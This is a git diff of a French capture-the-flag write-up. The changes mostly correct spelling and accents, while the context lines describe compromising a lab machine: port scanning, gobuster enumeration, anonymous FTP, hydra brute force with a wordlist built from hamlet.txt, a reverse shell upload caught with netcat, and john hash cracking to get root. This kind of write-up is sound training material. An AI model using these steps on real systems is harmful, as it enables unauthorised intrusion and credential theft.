@@ -15,11 +15,12 @@ This is a fairly straightforward CTF-like room in which you will play with an un
 
 ### What is Michael's password?
 
-##### j'ai utilise mon script pour le scan des ports et la decouverte des services (python3 scan_machine.py --host $IP).<br>
+#### J'ai utilisé mon script pour scanner les ports et découvrir les services (python3 scan_machine.py --host $IP).<br>
+
 
 !['SCAN'](IMAGES/scan.png)
 
-##### UTILISONS GOBUSTER POUR ENUMERE LES PAGES  <br><br>
+##### UTILISONS GOBUSTER POUR ÉNUMÉRER LES PAGES  <br><br>
 
 ```bash
 gobuster dir -u http://$IP -w /usr/share/wordlists/dirb/common.txt -x bak,js,txt,php
@@ -44,8 +45,7 @@ nc $IP 501
 
 !['ncimage'](IMAGES/0.png)
 
-on recherche sur google la reponse : The gallows-maker
-
+On recherche la réponse sur Google : The gallows-maker.
 
 #### CONNEXION FTP (ANON)
 ```bash
@@ -64,7 +64,7 @@ get ufw.status
 !['source'](IMAGES/curl_page.png)
 
 
-##### ON RECUPERE LE FICHIER ET FAIT UN SELECTION DES MOTS ENTRE 12 ET 14 CARACTERES
+##### ON RÉCUPÈRE LE FICHIER ET ON SÉLECTIONNE LES MOTS COMPRIS ENTRE 12 ET 14 CARACTÈRES
 <br>
 
 ```bash
@@ -74,7 +74,7 @@ curl -s http://$IP/hamlet.txt | tr '[:upper:]' '[:lower:]' | grep -Eo '[a-zA-Z0-
 !['HAMLET'](IMAGES/get_hamlet.png)
 <br><br>
 BRUTE FORCE DU PAGE DE LOGIN PORT : 8000 <br>
-le nom d'utilisateur ghost est le pseudo que michael utilise voir page source
+Le nom d'utilisateur ghost est le pseudonyme utilisé par Michael, comme on peut le voir dans le code source de la page.
 <br>
 
 ```bash
@@ -110,7 +110,7 @@ hydra -L user.txt -p $password ftp://$IP
 ```
 !['brutef'](IMAGES/2.png)
 
-#### flag trouve ensuite get flag et cat flag
+#### flag trouve get flag et cat flag
 
 ##### ON RETOURNE SUR LA PAGE PROJET > DOCUMENT > IMPORT (revshell.php)
 
@@ -123,7 +123,7 @@ nc -lvnp $port
 !['SHELL'](IMAGES/apercushell.png)
 
 
-PAGE SOURCE DANS SUR PORT 8000 ET DECLENCHER LE SHELL AVEC CURL
+PAGE SOURCE DANS SUR PORT 8000 ET DECLENCHEMENT DU SHELL AVEC CURL
 <br><br>
 
 !['source'](IMAGES/3.png)
@@ -165,7 +165,7 @@ C'est un hash (hachage cryptographique) de mot de passe généré avec l'algorit
 
 !['john'](IMAGES/5.png)
 
-##### ON A ACCESS ROOT ON SE CONNECTE ET RECUP LE FLAG
+##### ON A ACCESS ROOT ON SE CONNECTE ET ON RECUP LE FLAG
 
 
 !['rootflag'](IMAGES/6.png)
